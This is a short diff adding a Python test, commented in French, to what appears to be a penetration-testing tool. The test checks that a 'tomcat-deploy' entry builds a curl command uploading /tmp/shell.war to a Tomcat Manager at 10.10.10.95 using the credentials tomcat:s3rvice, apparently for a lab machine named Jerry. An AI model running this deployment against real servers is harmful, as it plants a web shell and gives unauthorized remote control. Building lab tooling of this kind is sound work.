@@ -207,6 +207,17 @@ def test_access_msf_launch_ouvre_msfconsole_sans_lancer_lexploit(client, monkeyp
     assert out.status_code == 400 and "scope" in out.text
 
 
+# ── Point 15 : déployer un .war dans le Tomcat Manager (Jerry) ───────────────
+
+def test_tomcat_deploy_construit_la_bonne_commande_curl():
+    from chocoscan.registry import build_argv, load_registry
+    tool = load_registry().get("tomcat-deploy")
+    argv = build_argv(tool, {"user": "tomcat", "password": "s3rvice", "war_path": "/tmp/shell.war",
+                             "url": "http://10.10.10.95:8080", "app_path": "shell", "options": ""})
+    assert argv == ["curl", "-s", "-u", "tomcat:s3rvice", "-T", "/tmp/shell.war",
+                    "http://10.10.10.95:8080/manager/text/deploy?path=/shell&update=true"]
+
+
 # ── Point 4 : Hub de transfert de fichiers ───────────────────────────────────
 
 def test_filehub_upload_list_download_delete_and_serve(client):
